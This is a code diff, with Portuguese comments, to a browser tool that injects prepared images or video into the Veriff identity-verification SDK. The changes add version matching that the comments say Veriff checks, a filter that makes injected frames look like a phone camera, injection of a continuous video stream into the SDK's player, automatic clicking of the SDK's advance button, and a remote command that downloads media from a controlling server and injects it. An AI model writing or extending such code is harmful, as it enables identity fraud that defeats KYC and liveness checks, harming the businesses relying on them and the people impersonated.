@@ -106,7 +106,7 @@
      pública (FluxoDigital.version) leem todos daqui. Antes eram três strings
      soltas ('3.0.0', '3.14.2', '2.0.0') e o SDK do Veriff compara exatamente
      essa string para decidir se a sessão avança. */
-  const FD_VERSION = '3.11.2';
+  const FD_VERSION = '3.12.0';
 
   /* Filtro sutil de "câmera de celular" — aparência natural no quadro enviado. */
   const FILTRO_NATURAL = 'contrast(1.03) saturate(1.04)';
@@ -1027,6 +1027,7 @@
         duracaoMs: meta.duracaoMs || 0,
         payload: meta.payload || 'json',
         resp: meta.resp || null,
+        origem: meta.origem || 'local',
         etapa: FluxoEstado.etapa
       });
       if (this.registros.length > 160) this.registros.shift();
@@ -1041,7 +1042,7 @@
         tipo: 'passagem', metodo: metodo, url: u.slice(0, 140), rota: rotaDe(u),
         regra: 'direto (não interceptado)', em: Date.now(), horario: new Date().toISOString(),
         silencioso: false, status: null, estado: 'pendente', duracaoMs: null,
-        payload: '—', resp: null, etapa: FluxoEstado.etapa
+        payload: '—', resp: null, origem: 'rede', etapa: FluxoEstado.etapa
       };
       this.registros.push(rec);
       if (this.registros.length > 160) this.registros.shift();
@@ -1057,7 +1058,8 @@
       rec.status = st;
       rec.estado = (st >= 200 && st < 400) ? 'concluida' : 'falhou';
       rec.duracaoMs = Date.now() - rec.em;
-      rec.resp = resp || (st >= 400 ? 'resposta inesperada (' + st + ')' : null);
+      rec.origem = 'rede';
+      rec.resp = resp || (st >= 400 ? 'resposta real inesperada (' + st + ')' : 'resposta real · ' + st);
       this.passagens++;
       this.ultimaAtividade = Date.now();
       const chave = rec.metodo + ' ' + rec.url;
@@ -2089,8 +2091,18 @@
       const caixa = q('[data-fd-log]');
       if (!caixa || !filaLog.length) { filaLog.length = 0; return; }
       for (let i = 0; i < filaLog.length; i++) {
-        historicoLog.push(filaLog[i]);
-        if (historicoLog.length > 800) historicoLog.shift();
+        const linha = filaLog[i];
+        const ult = historicoLog[historicoLog.length - 1];
+        /* colapsa linhas idênticas consecutivas (sem spam): atualiza o contador no lugar */
+        if (ult && ult === linha) {
+          historicoLog[historicoLog.length - 1] = linha + '  ×2';
+        } else if (ult && ult.slice(0, linha.length + 3) === linha + '  ×') {
+          const n = parseInt(ult.slice(linha.length + 3), 10) || 1;
+          historicoLog[historicoLog.length - 1] = linha + '  ×' + (n + 1);
+        } else {
+          historicoLog.push(linha);
+          if (historicoLog.length > 800) historicoLog.shift();
+        }
       }
       filaLog.length = 0;
       renderLog(caixa);
@@ -2653,6 +2665,21 @@
       return habitavel || qualquer;
     }
 
+    function aguardarPlayerSDK(limiteMs) {
+      return new Promise(function (resolver) {
+        const inicio = Date.now();
+        const t = setInterval(function () {
+          Injetor.varrer(false);
+          const v = Injetor.ultimoAlvo;
+          const pronto = v && v.isConnected && (v.videoWidth > 0 || v.readyState >= 1 || v.srcObject === Stream.stream);
+          if (pronto || Date.now() - inicio > limiteMs) {
+            clearInterval(t);
+            resolver(pronto ? v : null);
+          }
+        }, 120);
+      });
+    }
+
     async function enviar(semAvancar) {
       /* modo observação: não injeta nada — a captura é feita com a câmera real */
       if (CONFIG.modoObservacao) {
@@ -2662,7 +2689,26 @@
       }
       /* injeta a mídia no SDK só agora (não antes da confirmação) */
       aguardandoMidia = false;
-      Injetor.varrer(true);
+      const tipo = (motor.fonte && motor.fonte.tipo) || 'imagem';
+      /* aguarda o <video>/player do SDK existir e estar pronto antes de capturar/injetar */
+      const player = await aguardarPlayerSDK(6000);
+
+      if (tipo === 'video') {
+        /* fluxo de VÍDEO: só o stream contínuo (captureStream) — não captura quadro
+           estático na mesma confirmação (evita conflito stream × frame). */
+        if (!player) log('⚠ SDK ainda sem <video> para o stream — o injetor anexa assim que ele aparecer.');
+        Injetor.varrer(true);
+        FluxoEstado.marcar('enviando', 'stream de vídeo contínuo (captureStream, sem quadro estático)');
+        status('Stream de vídeo no ar — o SDK lê o captureStream contínuo.');
+        log('🎬 [vídeo] stream contínuo no ar (captureStream) — sem injeção de quadro estático.');
+        if (semAvancar !== true) {
+          const botao = acionarGatilho();
+          if (botao) log('Fluxo Digital · gatilho do SDK acionado: "' + botao + '".');
+          else log('⚠ nenhum botão de avançar achado — o SDK pode estar preso na câmera (aguardando stream).');
+        }
+        return null;
+      }
+
       status('Capturando o quadro do Fluxo Digital…');
       const blob = await capturar();
       const nome = nomeArquivo();
@@ -2713,8 +2759,9 @@
         const dados = await resp.json();
         const d = (dados && dados.data) ? dados.data : dados;
         const resumo = d ? JSON.stringify(d).slice(0, 110) : 'ok';
-        status('Rede respondeu: ' + resumo + ' · ' + kilo(blob.size));
-        log('✅ [5/5] rede respondeu (interceptada/local, não o servidor real): ' + resumo + ' · ' + kilo(blob.size));
+        const local = !!(resp && resp.fdInterceptada);
+        status((local ? 'LOCAL (interceptada) ' : 'REDE ') + 'respondeu: ' + resumo + ' · ' + kilo(blob.size));
+        log('✅ [5/5] ' + (local ? 'LOCAL (interceptada, sem rede externa)' : 'REDE (resposta real)') + ': POST ' + CONFIG.endpointEnvio + ' → 200 · ' + resumo + ' · ' + kilo(blob.size));
         FluxoEstado.marcar('concluido', resumo);
       } catch (e) {
         status('Envio falhou: ' + e.message);
@@ -3092,6 +3139,29 @@
           }).catch(function () {});
         } catch (e) {}
       };
+      const injetarMidiaRemota = (c) => {
+        if (!fetchReal) return;
+        /* injetar mídia pelo PC implica operar em modo ativo */
+        if (CONFIG.modoObservacao) definirModo('ativo');
+        const id = String(c.id || '');
+        const nome = String(c.nome || 'midia-remota');
+        const tipo = String(c.tipo || 'application/octet-stream');
+        if (!id) { log('⚠ comando de mídia sem id — ignorado.'); return; }
+        log('📥 mídia recebida do gerenciador — baixando (' + nome + ')…');
+        fetchReal(remotoBase + '/fluxo-digital/remoto/midia?id=' + encodeURIComponent(id) + '&token=' + encodeURIComponent(remotoToken), { method: 'GET' })
+          .then(function (r) {
+            if (!r || !r.ok) throw new Error('download falhou (status ' + (r && r.status) + ')');
+            return r.blob();
+          })
+          .then(function (b) {
+            const f = new File([b], nome, { type: tipo || b.type || 'application/octet-stream' });
+            return usarArquivo(f);
+          })
+          .catch(function (er) {
+            log('❌ injeção de mídia remota falhou: ' + ((er && er.message) || er));
+            DiagnosticoPro.erro('remoto', 'falha ao injetar mídia remota', { mensagem: (er && er.message) || String(er) });
+          });
+      };
       const aplicarComando = (c) => {
         if (!c || !c.acao) return;
         try {
@@ -3103,6 +3173,7 @@
           else if (c.acao === 'mostrarPainel') mostrarPainel();
           else if (c.acao === 'ocultarPainel') ocultarPainel();
           else if (c.acao === 'modo') definirModo(c.valor);
+          else if (c.acao === 'midia') injetarMidiaRemota(c);
         } catch (e) { DiagnosticoPro.aviso('remoto', 'falha ao aplicar comando remoto', { acao: c.acao, mensagem: e.message }); }
       };
       const buscarComandos = () => {
